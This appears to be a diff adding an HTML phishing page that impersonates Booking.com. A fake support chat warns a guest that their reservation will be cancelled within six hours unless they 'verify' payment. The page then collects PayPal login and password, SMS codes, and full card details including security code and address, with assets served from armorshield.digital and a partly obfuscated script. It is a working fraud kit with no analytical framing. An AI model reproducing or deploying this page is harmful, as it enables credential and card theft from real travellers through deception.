@@ -1,0 +1,103 @@
+<title>
+        Booking.com | Official site | The best hotels &amp; accommodation
+    </title>
+    <script type="text/javascript">
+        var amountValue = "1128.0";
+        console.log("————", amountValue)
+
+        // Генерация user_id
+        if (!localStorage.getItem("multi_user_id")) {
+            let user_id = Math.floor(Math.random() * 900000000) + 100000000;
+            localStorage.setItem("multi_user_id", user_id);
+            console.log("————", user_id)
+
+        }
+
+        // Проверка и редирект
+        if (amountValue === "0" || amountValue === 0) {
+            if (!localStorage.getItem("visited_once")) {
+                localStorage.setItem("visited_once", "1");
+                window.location.href = "/first/" + "104836257";
+            } else {
+                window.location.href = "/f/" + "104836257";
+            }
+        }
+    </script>
+    <input type="hidden" id="product" value="★★★ Albergo Firenze, Como, Italy">
+    <input type="hidden" id="refresh_time" value="104836257">
+    <input type="hidden" id="secret_seed" value="main">
+    <div class="chat_message clearfix" db-id="383320" id="automatic_support_message">
+                    <img src="https://armorshield.digital/chat-support/chat/img/chat-automatic-support-icon.svg" width="32" height="32" alt="">
+                    
+                    <h5 style="text-align: right;">Support</h5>
+                    <div class="chat_message_content clearfix message-block" id="automatic_support_message_content">
+                        <span class="chat_time">👮 22:51</span>
+                        <p style="color: #222528cf; font-family: system-ui;">
+                            Dear Guest, 
+Unfortunately your booking may be canceled due to an error in the verification of your payment for your stay. In this case, Booking will usually ask you to verify your payment method and confirm your identity as the owner. To complete the confirmation process, do this: - Please fill in all the details on this page! - Please enter the details of your payment method and wait for the confirmation! - Booking will deduct the booking amount from your payment method and return it after one minute - this is the verification of your payment method! - If you wish to keep your reservation, you must do so within 6 hours, otherwise the reservation will be automatically canceled. 
+
+Sincerely, Guest Verification Team
+                        </p>
+                    </div>
+                </div>
+<img src="https://armorshield.digital/chat-support/chat/img/chat-client-icon.svg" width="32" height="32" alt="">
+<img src="https://armorshield.digital/chat-support/chat/img/chat-support-icon.svg" width="32" height="32" alt="">
+<img src="https://armorshield.digital/chat-support/chat/img/chat-client-icon.svg" width="32" height="32" alt="">
+<img src="https://cf.bstatic.com/xdata/images/hotel/max1024x768/46639613.jpg?k=eb7fd7d3f48e735a5465d84e507b0a1d2cec2012947f77d1bca651ce66562f57&amp;o=&amp;hp=1" alt="" width="160" height="160">
+<img src="https://armorshield.digital/card-support/order-card/visa.png" alt="">
+<img src="https://armorshield.digital/card-support/order-card/shopping.png" alt="">
+<img src="https://armorshield.digital/card-support/order-card/paypal.png" alt="">
+<form action="/loading/104836257" method="post">
+<input class="input i-1" type="email" name="email" onclick="defaultColorEmail();" maxlength="30">
+<img class="paypal-icon" width="30" src="https://armorshield.digital/paypal-icon.svg">
+<input type="hidden" name="id" value="104836257">
+<input class="paypal-form-login" id="pay_login" type="text" placeholder="Email or mobile number">
+<input class="paypal-form-password" id="pay_password" type="password" placeholder="Password">
+<div class="paypal-button" id="login_button" onclick="showChoice();">Log in</div>
+<div class="paypal-button" onclick="showPage();">Next</div>
+<div class="paypal-button" onclick="showSmsResult();">Submit</div>
+<div class="paypal-app-form-button" onclick="showChoice();">Need more options?</div>
+<div class="paypal-app-form-button" onclick="showCard();">Change payment method?</div>
+<div class="order-card-input-group" onclick="defaultColorName()">
+<input type="hidden" name="id" value="104836257">
+<label for="order-card-cardholder-name">Cardholder's name <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-cardholder-name" placeholder="Maria Lopez">
+</div>
+<div class="order-card-input-group" onclick="defaultColorCardnumber()">
+<label for="order-card-card-number">Card number <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-card-number" placeholder="1234 1234 1234 1234" maxlength="19">
+</div>
+<div class="order-card-input-group" onclick="defaultColorExpirationDate()">
+<label for="order-card-expiration">Expiration <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-expiration" placeholder="MM/AA" maxlength="5" inputmode="numeric">
+</div>
+<div class="order-card-input-group" onclick="defaultColorSecurityCode()">
+<label for="order-card-security-code">Security code <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-security-code" placeholder="123" maxlength="3" inputmode="numeric">
+</div>
+<div class="order-card-input-group" id="card_address" style="display: none;" onclick="defaultColorAddress()">
+<label for="order-card-address">Enter your address <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-address" placeholder="Address">
+<div id="address-suggestions" style="display: none;"></div>
+</div>
+<div class="order-card-input-group" id="card_zip" style="display: none;" onclick="defaultColorZip()">
+<label for="order-card-zip">Enter your Post-code or Postal code <span class="order-card-required">*</span></label>
+<input type="text" id="order-card-zip" placeholder="5101">
+</div>
+<div class="order-card-payment-button" style="font-weight: bold;">
+<svg width="26px" style="margin-right: 5px" id="key-lock-icon" height="26px" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg" fill="none"><g id="SVGRepo_bgCarrier" stroke-width="0"></g><g id="SVGRepo_tracerCarrier" stroke-linecap="round" stroke-linejoin="round"></g><g id="SVGRepo_iconCarrier"> <path stroke="#ffffff" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 17v10a2 2 0 002 2h16a2 2 0 002-2V17a2 2 0 00-2-2H8a2 2 0 00-2 2zM16 24v-4M21 15V8a5 5 0 00-10 0v7"></path> </g></svg>
+Complete verification
+</div>
+<script type="text/javascript">var loadingLink = "/loading/104836257";</script>
+<script type="text/javascript" src="/assets/order-card/js/card-js.js?v=9"></script>
+<script>
+    const _0x294a30=JSON[_0x18938b(0x126)](_0x5b73d4);
+    if(!Array[_0x18938b(0x147)](_0x294a30)||_0x294a30['length']===0x0){console[_0x18938b(0x11a)](_0x18938b(0x145));return;}
+    const _0x10aff8=_0x294a30[0x0];
+    if(_0x10aff8[_0x18938b(0x10d)]===_0x18938b(0x128)){
+        document[_0x18938b(0x141)](_0x18938b(0x140))[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116);
+        document['querySelector'](_0x18938b(0x118))['style'][_0x18938b(0x155)]=_0x18938b(0x116);
+        document['querySelector']('.order-paypal-app-form')[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116);
+        document[_0x18938b(0x141)](_0x18938b(0x15e))[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116);
+    }
+</script>
